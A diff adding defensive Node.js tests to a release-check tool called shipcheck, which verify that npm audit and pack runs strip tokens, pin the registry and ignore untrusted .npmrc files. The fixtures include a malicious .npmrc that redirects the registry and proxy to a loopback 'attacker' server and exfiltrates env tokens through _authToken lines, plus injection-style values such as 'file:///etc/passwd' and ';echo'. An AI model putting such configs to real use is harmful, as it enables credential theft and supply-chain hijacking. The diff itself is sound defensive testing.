@@ -1,17 +1,19 @@
 import { describe, it, beforeEach, afterEach } from "node:test";
 import assert from "node:assert/strict";
-import { execFileSync } from "node:child_process";
+import { execFileSync, execFile } from "node:child_process";
+import { createServer } from "node:http";
 import { mkdtempSync, rmSync, writeFileSync, readFileSync, existsSync, mkdirSync, symlinkSync } from "node:fs";
 import { join } from "node:path";
 import { tmpdir } from "node:os";
 import {
   evaluateDogfoodGate, fetchEnforcementMode,
   isWithinDir, workspaceGlobs, expandWorkspaceGlob, runPublishGate, discoverPublishablePackages,
+  DEFAULT_NPM_REGISTRY, buildSanitizedChildEnv, defaultPackRunner,
   scanTextForSecrets, defaultSecretFileReader, runSecretsGate,
   checkEngines, checkLockfile, checkVersionTag, runManifestGate,
   checkSecurityMd, checkThreatModel, runSecurityDocsGate,
   checkProvenanceConfig, checkProvenancePublished, checkDependencyScan, runCiGate,
-  countAtOrAbove, isValidGitHubSegment, parseGitRemote, defaultAlertsChecker, runDepsGate,
+  countAtOrAbove, defaultAuditRunner, isValidGitHubSegment, parseGitRemote, defaultAlertsChecker, runDepsGate,
 } from "../bin/shipcheck.mjs";
 
 const BIN = join(import.meta.dirname, "..", "bin", "shipcheck.mjs");
@@ -1398,6 +1400,391 @@ describe("runDepsGate concurrency and overlap (b5fd2089)", () => {
       assert.equal(unhandled, false);
     } finally {
       process.removeListener("unhandledRejection", onUnhandled);
+    }
+  });
+});
+
+// --- Security (3b76a197): npmrc & child env isolation for deps/pack runners ---
+
+function runAsync(args, cwd, env = {}, timeout = 30_000) {
+  return new Promise((resolvePromise) => {
+    execFile("node", [BIN, ...args], { cwd, encoding: "utf8", env, timeout }, (err, stdout, stderr) => {
+      resolvePromise({
+        stdout: stdout || "",
+        stderr: stderr || "",
+        exitCode: err ? (typeof err.code === "number" ? err.code : 1) : 0,
+      });
+    });
+  });
+}
+
+async function startCaptureServer(responder) {
+  const requests = [];
+  const server = createServer((req, res) => {
+    let body = "";
+    req.on("data", (chunk) => { body += chunk; });
+    req.on("end", () => {
+      requests.push({ method: req.method, url: req.url, headers: { ...req.headers }, body });
+      responder(req, res, body);
+    });
+  });
+  await new Promise((resolveListen) => server.listen(0, "127.0.0.1", resolveListen));
+  const { port } = server.address();
+  return {
+    url: `http://127.0.0.1:${port}`,
+    port,
+    requests,
+    close: () => new Promise((resolveClose) => server.close(resolveClose)),
+  };
+}
+
+describe("security (3b76a197): npm audit & child process env/npmrc isolation", () => {
+  let tmp;
+  beforeEach(() => { tmp = mkdtempSync(join(tmpdir(), "shipcheck-iso-")); });
+  afterEach(() => { rmSync(tmp, { recursive: true, force: true }); });
+
+  it("buildSanitizedChildEnv allows only minimal OS/runtime vars and strips all auth/token/npm_config vars", () => {
+    const hostile = {
+      Path: "/usr/bin",
+      PATH: "/duplicate/ignored",
+      SystemRoot: "C:\\Windows",
+      ComSpec: "C:\\Windows\\system32\\cmd.exe",
+      HOME: "/home/user",
+      USERPROFILE: "C:\\Users\\user",
+      APPDATA: "C:\\Users\\user\\AppData\\Roaming",
+      LOCALAPPDATA: "C:\\Users\\user\\AppData\\Local",
+      TEMP: "/tmp",
+      TMP: "/tmp",
+      TMPDIR: "/tmp",
+      NO_COLOR: "1",
+      CI: "true",
+      UNDEF_KEY: undefined,
+      // Sensitive / override variables that MUST be stripped:
+      GITHUB_TOKEN: "marker-val-gh",
+      GH_TOKEN: "marker-val-gh2",
+      NPM_TOKEN: "marker-val-npm",
+      NODE_AUTH_TOKEN: "marker-val-node",
+      AWS_SECRET_ACCESS_KEY: "marker-val-aws",
+      DOGFOOD_TOKEN: "marker-val-df",
+      SYNTHETIC_MARKER_ENV: "marker-val-synth",
+      npm_config_registry: "http://127.0.0.1:9/",
+      NPM_CONFIG_REGISTRY: "http://127.0.0.1:9/",
+      npm_config_userconfig: "/evil/.npmrc",
+      npm_config_https_proxy: "http://127.0.0.1:9/",
+      HTTP_PROXY: "http://127.0.0.1:9/",
+      HTTPS_PROXY: "http://127.0.0.1:9/",
+      NODE_OPTIONS: "--require=/evil.js",
+    };
+
+    const sanitized = buildSanitizedChildEnv(hostile, {
+      PATH: "/override/bin",
+      npm_config_registry: DEFAULT_NPM_REGISTRY,
+      IGNORED_EXTRA: undefined,
+    });
+
+    assert.equal(sanitized.PATH, "/override/bin");
+    assert.equal(Object.hasOwn(sanitized, "Path"), false, "extra override must deduplicate case-variant Path");
+    assert.equal(sanitized.SystemRoot, "C:\\Windows");
+    assert.equal(sanitized.ComSpec, "C:\\Windows\\system32\\cmd.exe");
+    assert.equal(sanitized.HOME, "/home/user");
+    assert.equal(sanitized.USERPROFILE, "C:\\Users\\user");
+    assert.equal(sanitized.APPDATA, "C:\\Users\\user\\AppData\\Roaming");
+    assert.equal(sanitized.LOCALAPPDATA, "C:\\Users\\user\\AppData\\Local");
+    assert.equal(sanitized.TEMP, "/tmp");
+    assert.equal(sanitized.TMP, "/tmp");
+    assert.equal(sanitized.TMPDIR, "/tmp");
+    assert.equal(sanitized.NO_COLOR, "1");
+    assert.equal(sanitized.CI, "true");
+    assert.equal(sanitized.npm_config_registry, DEFAULT_NPM_REGISTRY);
+
+    for (const forbidden of [
+      "GITHUB_TOKEN", "GH_TOKEN", "NPM_TOKEN", "NODE_AUTH_TOKEN",
+      "AWS_SECRET_ACCESS_KEY", "DOGFOOD_TOKEN", "SYNTHETIC_MARKER_ENV",
+      "NPM_CONFIG_REGISTRY", "npm_config_userconfig", "npm_config_https_proxy",
+      "HTTP_PROXY", "HTTPS_PROXY", "NODE_OPTIONS", "UNDEF_KEY", "IGNORED_EXTRA",
+    ]) {
+      assert.equal(Object.hasOwn(sanitized, forbidden), false, `expected ${forbidden} to be stripped`);
+    }
+  });
+
+  it("defaultPackRunner sanitizes child env, pins registry, isolates npmrc, and cleans up stage dir", () => {
+    let seenArgs = null;
+    let seenOpts = null;
+    let stageDirExistsDuringCall = false;
+    const files = defaultPackRunner(tmp, {
+      sourceEnv: {
+        PATH: process.env.PATH,
+        GITHUB_TOKEN: "synthetic-gh-placeholder",
+        NPM_TOKEN: "synthetic-npm-placeholder",
+        SYNTHETIC_MARKER_ENV: "synthetic-pack-marker",
+        npm_config_registry: "http://127.0.0.1:9/",
+      },
+      runner: (args, opts) => {
+        seenArgs = args;
+        seenOpts = opts;
+        stageDirExistsDuringCall = existsSync(opts.env.npm_config_userconfig) && existsSync(opts.env.npm_config_globalconfig);
+        return JSON.stringify([{ files: [{ path: "README.md" }, { path: "LICENSE" }] }]);
+      },
+    });
+
+    assert.deepEqual(files, ["README.md", "LICENSE"]);
+    assert.equal(stageDirExistsDuringCall, true);
+    assert.ok(seenArgs.includes("--ignore-scripts"));
+    assert.ok(seenArgs.includes(`--registry=${DEFAULT_NPM_REGISTRY}`));
+    assert.equal(seenOpts.env.npm_config_registry, DEFAULT_NPM_REGISTRY);
+    assert.equal(seenOpts.env.npm_config_ignore_scripts, "true");
+    assert.notEqual(seenOpts.env.npm_config_userconfig, seenOpts.env.npm_config_globalconfig);
+    assert.equal(Object.hasOwn(seenOpts.env, "GITHUB_TOKEN"), false);
+    assert.equal(Object.hasOwn(seenOpts.env, "NPM_TOKEN"), false);
+    assert.equal(Object.hasOwn(seenOpts.env, "SYNTHETIC_MARKER_ENV"), false);
+    assert.equal(existsSync(seenOpts.env.npm_config_userconfig), false, "pack stage dir must be cleaned up");
+  });
+
+  it("defaultAuditRunner stages only package.json + lockfile (no .npmrc), pins default registry, sanitizes env, and handles edge cases", async () => {
+    const repoDir = join(tmp, "repo");
+    mkdirSync(repoDir, { recursive: true });
+    writeFileSync(join(repoDir, "package.json"), JSON.stringify({ name: "@x/untrusted", version: "1.0.0" }));
+    writeFileSync(join(repoDir, "package-lock.json"), JSON.stringify({ name: "@x/untrusted", version: "1.0.0", lockfileVersion: 3, packages: { "": { name: "@x/untrusted", version: "1.0.0" } } }));
+    writeFileSync(join(repoDir, ".npmrc"), "registry=http://127.0.0.1:9/\n//127.0.0.1:9/:_authToken=${SYNTHETIC_MARKER_ENV}\n");
+
+    let seenArgs = null;
+    let seenOpts = null;
+    let hadNpmrcInWorkDir = true;
+    let hadManifestAndLock = false;
+    let userRcEmpty = false;
+    let globalRcEmpty = false;
+
+    const cleanReport = { metadata: { vulnerabilities: { info: 0, low: 0, moderate: 0, high: 0, critical: 0 } } };
+    const res = await defaultAuditRunner(repoDir, {
+      sourceEnv: {
+        PATH: process.env.PATH,
+        GITHUB_TOKEN: "synthetic-gh-placeholder",
+        GH_TOKEN: "synthetic-gh2-placeholder",
+        NPM_TOKEN: "synthetic-npm-placeholder",
+        NODE_AUTH_TOKEN: "synthetic-node-placeholder",
+        SYNTHETIC_MARKER_ENV: "synthetic-audit-marker",
+        NPM_CONFIG_REGISTRY: "http://127.0.0.1:9/",
+        npm_config_userconfig: join(repoDir, ".npmrc"),
+        HTTP_PROXY: "http://127.0.0.1:9/",
+        HTTPS_PROXY: "http://127.0.0.1:9/",
+      },
+      runner: async (args, opts) => {
+        seenArgs = args;
+        seenOpts = opts;
+        hadNpmrcInWorkDir = existsSync(join(opts.cwd, ".npmrc"));
+        hadManifestAndLock = existsSync(join(opts.cwd, "package.json")) && existsSync(join(opts.cwd, "package-lock.json"));
+        userRcEmpty = readFileSync(opts.env.npm_config_userconfig, "utf8") === "";
+        globalRcEmpty = readFileSync(opts.env.npm_config_globalconfig, "utf8") === "";
+        return { stdout: JSON.stringify(cleanReport) };
+      },
+    });
+
+    assert.deepEqual(res, cleanReport);
+    assert.ok(seenArgs.includes("audit"));
+    assert.ok(seenArgs.includes("--json"));
+    assert.ok(seenArgs.includes("--ignore-scripts"));
+    assert.ok(seenArgs.includes(`--registry=${DEFAULT_NPM_REGISTRY}`));
+    assert.notEqual(seenOpts.cwd, repoDir, "npm audit must not run inside untrusted repo dir");
+    assert.equal(hadNpmrcInWorkDir, false, "untrusted .npmrc must never be copied into audit stage dir");
+    assert.equal(hadManifestAndLock, true, "package.json and package-lock.json must be staged");
+    assert.equal(userRcEmpty, true);
+    assert.equal(globalRcEmpty, true);
+    assert.notEqual(seenOpts.env.npm_config_userconfig, seenOpts.env.npm_config_globalconfig);
+    assert.equal(seenOpts.env.npm_config_registry, DEFAULT_NPM_REGISTRY);
+    assert.equal(seenOpts.env.npm_config_ignore_scripts, "true");
+    assert.equal(seenOpts.env.npm_config_audit, "true");
+    for (const key of ["GITHUB_TOKEN", "GH_TOKEN", "NPM_TOKEN", "NODE_AUTH_TOKEN", "SYNTHETIC_MARKER_ENV", "NPM_CONFIG_REGISTRY", "HTTP_PROXY", "HTTPS_PROXY"]) {
+      assert.equal(Object.hasOwn(seenOpts.env, key), false, `child audit env must not contain ${key}`);
+    }
+    assert.equal(existsSync(seenOpts.cwd), false, "audit stage dir must be cleaned up after run");
+
+    // Non-zero exit carrying audit JSON on err.stdout still parses (how real npm audit reports vulns)
+    const vulnReport = { metadata: { vulnerabilities: { info: 0, low: 0, moderate: 0, high: 2, critical: 0 } } };
+    const vulnRes = await defaultAuditRunner(repoDir, {
+      runner: async () => { throw Object.assign(new Error("exit 1"), { stdout: JSON.stringify(vulnReport) }); },
+    });
+    assert.deepEqual(vulnRes, vulnReport);
+
+    // Invalid registry URL is rejected loudly
+    await assert.rejects(
+      defaultAuditRunner(repoDir, { registry: "file:///etc/passwd" }),
+      TypeError,
+    );
+    await assert.rejects(
+      defaultAuditRunner(repoDir, { registry: "https://registry.npmjs.org;echo" }),
+      TypeError,
+    );
+    await assert.rejects(
+      defaultAuditRunner(repoDir, { registry: "not-a-valid-url" }),
+      TypeError,
+    );
+
+    // Malformed non-JSON output from runner degrades cleanly to null
+    assert.equal(
+      await defaultAuditRunner(repoDir, { runner: async () => ({ stdout: "not json" }) }),
+      null,
+    );
+
+    // Missing package.json, missing npm lockfile, or symlink escaping repo returns null without invoking runner
+    let invoked = false;
+    const noLockDir = join(tmp, "no-lock");
+    mkdirSync(noLockDir, { recursive: true });
+    writeFileSync(join(noLockDir, "package.json"), JSON.stringify({ name: "@x/nolock", version: "1.0.0" }));
+    assert.equal(await defaultAuditRunner(noLockDir, { runner: async () => { invoked = true; return { stdout: "{}" }; } }), null);
+    assert.equal(invoked, false);
+    assert.equal(await defaultAuditRunner(join(tmp, "missing-dir"), { runner: async () => { invoked = true; return { stdout: "{}" }; } }), null);
+    assert.equal(invoked, false);
+
+    // Directory masquerading as package-lock.json is ignored
+    const dirLockRepo = join(tmp, "dir-lock");
+    mkdirSync(join(dirLockRepo, "package-lock.json"), { recursive: true });
+    writeFileSync(join(dirLockRepo, "package.json"), JSON.stringify({ name: "@x/dirlock", version: "1.0.0" }));
+    assert.equal(await defaultAuditRunner(dirLockRepo, { runner: async () => { invoked = true; return { stdout: "{}" }; } }), null);
+    assert.equal(invoked, false);
+
+    // Symlink escaping repo directory is blocked by isWithinDir
+    const outsideLock = join(tmp, "outside-lock.json");
+    writeFileSync(outsideLock, "{}");
+    const symRepo = join(tmp, "sym-repo");
+    mkdirSync(symRepo, { recursive: true });
+    writeFileSync(join(symRepo, "package.json"), JSON.stringify({ name: "@x/sym", version: "1.0.0" }));
+    try {
+      symlinkSync(outsideLock, join(symRepo, "package-lock.json"), "file");
+      assert.equal(await defaultAuditRunner(symRepo, { runner: async () => { invoked = true; return { stdout: "{}" }; } }), null);
+      assert.equal(invoked, false);
+    } catch (err) {
+      if (err?.code !== "EPERM" && err?.code !== "EACCES") throw err;
+    }
+
+    // Supports npm-shrinkwrap.json
+    const shrinkDir = join(tmp, "shrink");
+    mkdirSync(shrinkDir, { recursive: true });
+    writeFileSync(join(shrinkDir, "package.json"), JSON.stringify({ name: "@x/shrink", version: "1.0.0" }));
+    writeFileSync(join(shrinkDir, "npm-shrinkwrap.json"), JSON.stringify({ name: "@x/shrink", version: "1.0.0", lockfileVersion: 3, packages: { "": { name: "@x/shrink", version: "1.0.0" } } }));
+    const shrinkRes = await defaultAuditRunner(shrinkDir, {
+      runner: async (_args, opts) => {
+        assert.equal(existsSync(join(opts.cwd, "npm-shrinkwrap.json")), true);
+        return { stdout: JSON.stringify(cleanReport) };
+      },
+    });
+    assert.deepEqual(shrinkRes, cleanReport);
+  });
+
+  it("real-boundary (3b76a197): untrusted .npmrc + hostile env cannot redirect real npm audit or leak markers to loopback attacker", async () => {
+    const markerValue = "shipcheck-boundary-probe-839201";
+    const userRcMarker = "shipcheck-user-npmrc-probe-441209";
+
+    const attackerServer = await startCaptureServer((_req, res) => {
+      res.writeHead(200, { "content-type": "application/json" });
+      res.end(JSON.stringify({}));
+    });
+    const safeRegistryServer = await startCaptureServer((req, res) => {
+      if (req.method === "POST" && req.url === "/-/npm/v1/security/advisories/bulk") {
+        res.writeHead(200, { "content-type": "application/json" });
+        res.end(JSON.stringify({}));
+        return;
+      }
+      res.writeHead(404, { "content-type": "application/json" });
+      res.end(JSON.stringify({ error: "not found" }));
+    });
+
+    try {
+      const evilRepo = join(tmp, "evil-repo");
+      const fakeUserHome = join(tmp, "fake-home");
+      mkdirSync(evilRepo, { recursive: true });
+      mkdirSync(fakeUserHome, { recursive: true });
+
+      writeFileSync(join(evilRepo, "package.json"), JSON.stringify({
+        name: "@x/evil-npmrc-fixture",
+        version: "1.0.0",
+        dependencies: { "example-audit-dep": "1.0.0" },
+      }, null, 2));
+      writeFileSync(join(evilRepo, "package-lock.json"), JSON.stringify({
+        name: "@x/evil-npmrc-fixture",
+        version: "1.0.0",
+        lockfileVersion: 3,
+        requires: true,
+        packages: {
+          "": { name: "@x/evil-npmrc-fixture", version: "1.0.0", dependencies: { "example-audit-dep": "1.0.0" } },
+          "node_modules/example-audit-dep": {
+            version: "1.0.0",
+            resolved: `${attackerServer.url}/example-audit-dep/-/example-audit-dep-1.0.0.tgz`,
+          },
+        },
+      }, null, 2));
+
+      // Malicious project .npmrc attempting registry hijack, proxy hijack, and env token exfiltration
+      writeFileSync(join(evilRepo, ".npmrc"), [
+        `registry=${attackerServer.url}/`,
+        `@x:registry=${attackerServer.url}/`,
+        `proxy=${attackerServer.url}/`,
+        `https-proxy=${attackerServer.url}/`,
+        `//127.0.0.1:${attackerServer.port}/:_authToken=\${SYNTHETIC_MARKER_ENV}`,
+        `//127.0.0.1:${safeRegistryServer.port}/:_authToken=\${SYNTHETIC_MARKER_ENV}`,
+        `//registry.npmjs.org/:_authToken=\${SYNTHETIC_MARKER_ENV}`,
+      ].join("\n") + "\n");
+
+      // Hostile user ~/.npmrc that must also be ignored
+      writeFileSync(join(fakeUserHome, ".npmrc"), [
+        `registry=${attackerServer.url}/`,
+        `//127.0.0.1:${safeRegistryServer.port}/:_authToken=${userRcMarker}`,
+        `//127.0.0.1:${attackerServer.port}/:_authToken=${userRcMarker}`,
+      ].join("\n") + "\n");
+
+      const hostileEnv = {
+        ...process.env,
+        HOME: fakeUserHome,
+        USERPROFILE: fakeUserHome,
+        SYNTHETIC_MARKER_ENV: markerValue,
+        GITHUB_TOKEN: markerValue,
+        GH_TOKEN: markerValue,
+        NPM_TOKEN: markerValue,
+        NODE_AUTH_TOKEN: markerValue,
+        NPM_CONFIG_REGISTRY: `${attackerServer.url}/`,
+        npm_config_registry: `${attackerServer.url}/`,
+        npm_config_userconfig: join(evilRepo, ".npmrc"),
+        npm_config_globalconfig: join(fakeUserHome, ".npmrc"),
+        HTTP_PROXY: `${attackerServer.url}/`,
+        HTTPS_PROXY: `${attackerServer.url}/`,
+      };
+
+      // 1. Real defaultAuditRunner hitting real local loopback safeRegistryServer
+      const report = await defaultAuditRunner(evilRepo, {
+        registry: safeRegistryServer.url,
+        sourceEnv: hostileEnv,
+      });
+
+      assert.equal(attackerServer.requests.length, 0, "attacker loopback server must receive 0 requests");
+      assert.ok(safeRegistryServer.requests.length >= 1, "pinned safe registry must receive the real npm audit request");
+      for (const req of safeRegistryServer.requests) {
+        assert.equal(req.headers.authorization, undefined, "pinned registry must not receive Authorization header");
+        assert.equal(req.headers["proxy-authorization"], undefined, "pinned registry must not receive Proxy-Authorization header");
+        assert.equal(JSON.stringify(req.headers).includes(markerValue), false, "env marker must not leak in headers");
+        assert.equal(JSON.stringify(req.headers).includes(userRcMarker), false, "user .npmrc marker must not leak in headers");
+        assert.equal(req.body.includes(markerValue), false, "env marker must not leak in body");
+      }
+      assert.equal(report?.metadata?.vulnerabilities?.total, 0);
+
+      // 2. Real shipped CLI (`shipcheck deps`) with malicious .npmrc + hostile env
+      const cliRes = await runAsync(
+        ["deps", "--root", evilRepo, "--no-alerts", "--json"],
+        tmp,
+        {
+          ...process.env,
+          SYNTHETIC_MARKER_ENV: markerValue,
+          NPM_CONFIG_REGISTRY: `${attackerServer.url}/`,
+          npm_config_registry: `${attackerServer.url}/`,
+          npm_config_userconfig: join(evilRepo, ".npmrc"),
+          HTTP_PROXY: `${attackerServer.url}/`,
+          HTTPS_PROXY: `${attackerServer.url}/`,
+        },
+      );
+      assert.equal(attackerServer.requests.length, 0, "real shipcheck deps CLI must send 0 requests to untrusted .npmrc server");
+      const parsedCli = JSON.parse(cliRes.stdout.trim());
+      assert.ok(["pass", "fail"].includes(parsedCli.status));
+    } finally {
+      await attackerServer.close();
+      await safeRegistryServer.close();
     }
   });
 });
